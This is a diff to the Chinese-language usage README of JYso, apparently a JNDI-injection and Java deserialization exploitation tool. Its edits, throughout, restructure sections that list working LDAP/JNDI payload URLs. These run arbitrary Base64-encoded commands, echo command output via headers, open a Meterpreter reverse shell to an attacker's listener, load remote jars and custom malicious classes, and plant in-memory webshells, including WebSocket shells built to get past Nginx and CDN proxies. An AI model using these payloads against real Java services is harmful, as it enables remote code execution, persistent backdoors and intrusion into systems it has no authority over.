@@ -1,5 +1,7 @@
 # 1 JNDIExploit 用法
 
+## 1.1 启动服务
+
 ```payload不区分大小写```
 
 使用 ```java -jar JYso-[version].jar --jndi -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
@@ -130,6 +132,13 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230706103914.png)
 
++ 直接命令执行示例：
+```
+ldap://127.0.0.1:1389/[Basic or TomcatBypass]/command/Base64/[base64_encoded_cmd]
+``` 
+
+## 1.2 Echo使用
+
 * 目前支持的所有 ```Echo``` 为
     * ```Bypass```: 用于rmi本地工厂类加载，通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
     * ```TomcatEcho```: 用于在中间件为 ```Tomcat``` 时命令执行结果的回显，通过添加自定义```header``` ```cmd: whoami```
@@ -151,15 +160,9 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
     * ```AllEcho```: 自动选择命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
     * ```command```：用于执行命令，如果命令有特殊字符，支持对命令进行 Base64编码后传输
 
-+ 直接命令执行示例：
-```
-ldap://127.0.0.1:1389/TomcatBypass/command/Base64/[base64_encoded_cmd]
-```    
-
 + Echo示例：
 ```
-jndi:ldap://127.0.0.1:1389/TomcatBypass/TomcatEcho
-jndi:ldap://127.0.0.1:1389/Basic/TomcatEcho
+jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EchoClass]
 ```
 
 效果图：
@@ -169,12 +172,12 @@ jndi:ldap://127.0.0.1:1389/Basic/TomcatEcho
 - 支持tomcatBypass路由直接上线msf：
 - 使用msf的java/meterpreter/reverse_tcp开启监听
 ```
-ldap://127.0.0.1:1389/TomcatBypass/Meterpreter/msf/[msf_ip]/[msf_port]
+ldap://127.0.0.1:1389/[Basic or TomcatBypass]/E-Meterpreter/msf/[msf_ip]/[msf_port]
 ```
 
 ---
 
-## 1.1 内存马
+## 1.3 内存马
 
 两种添加方式：
 
@@ -232,6 +235,8 @@ jndi:ldap://127.0.0.1:1389/Basic/tomcatfilterjmx/shell
 * ```TomcatExecutor``` : Executor 内存马，`cmd命令回显`
 * ```TomcatUpgrade```: TomcatUpgrade 内存马，`cmd命令回显`
 * ```Struts2ActionMS```: Action 类型内存马
+
+
 * ```cmsMSBYNC```: 绕过Nginx、CDN代理限制的 WebSocket 马，路径`/x`
 * ```proxyMSBYNC```: 绕过Nginx、CDN代理限制的 WebSocket 马，路径`/x`
 * ```WsResin```: 适配 Resin 的 WebSocket 马，请求头中`Upgrade: websocket`
@@ -239,10 +244,13 @@ jndi:ldap://127.0.0.1:1389/Basic/tomcatfilterjmx/shell
 * ```MsTSJproxy```: 适配Tomcat、Spring、Jetty的 WebSocket 马，路径`/proxy`
 * ```WsWeblogic```: 适配 Weblogic 的 WebSocket 马，路径`/path`
 * ```WSWebsphereProxy```: 适配 Websphere 的 WebSocket 马，路径`/path`
+```
+ldap://127.0.0.1:1389/Basic/E-[className]
+```
 
 ---
 
-## 1.2 BeanShell1 与 Clojure 利用链的拓展
+## 1.4 BeanShell1 与 Clojure 利用链的拓展
 
 对于 `BeanShell1` 及 `Clojure` 这两个基于脚本语言解析的漏利用方式。
 
@@ -279,7 +287,7 @@ jndi:ldap://127.0.0.1:1389/Deserialization/Clojure/command/Base64/whoami
 
 ---
 
-## 1.3 C3P04的使用
+## 1.5 C3P04的使用
 
 * 远程加载 Jar 包
     * C3P04 'remoteJar-http://1.1.1.1.com/1.jar'
@@ -295,7 +303,7 @@ jndi:ldap://127.0.0.1:1389/Deserialization/C3P04/command/Base64/[base64_encoded_
 
 ---
 
-## 1.4 SignedObject 二次反序列化 Gadget
+## 1.6 SignedObject 二次反序列化 Gadget
 
 用来进行某些场景的绕过（常见如 TemplatesImpl 黑名单，CTF 中常出现的 CC 无数组加黑名单等）
 
@@ -321,7 +329,7 @@ jndi:ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:common
 
 ---
 
-## 1.5 Deserialization路由
+## 1.7 Deserialization路由
 
 | Gadget                                      | 依赖                                                                                                                                                                                                                                                                         | ps            |
 |:--------------------------------------------|:---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------|---------------|
@@ -495,7 +503,7 @@ jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/BC
 jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/whoami
 ```
 
-## 1.6 其他利用链拓展
+## 1.8 其他利用链拓展
 
 对于除了以上的利用链,使用的是 `TemplatesImpl` 类来实现。
 
@@ -503,7 +511,7 @@ jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/wh
 jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections3/command/Base64/whoami
 ```
 
-## 1.7 任意自定义代码
+## 1.9 任意自定义代码
 
 对于使用了 `TemplatesImpl` 类来实现的链子来说，可以使用此方法
 
@@ -518,7 +526,7 @@ jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections3/command/Base64/wh
 jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections3/command/Base64/LF#/tmp/evil.class-org
 ```
 
-## 1.8 利用链探测
+## 2.0 利用链探测
 
 参考了 kezibei 师傅的 URLDNS 项目，实际情况可能有如下几种情况导致问题：
 
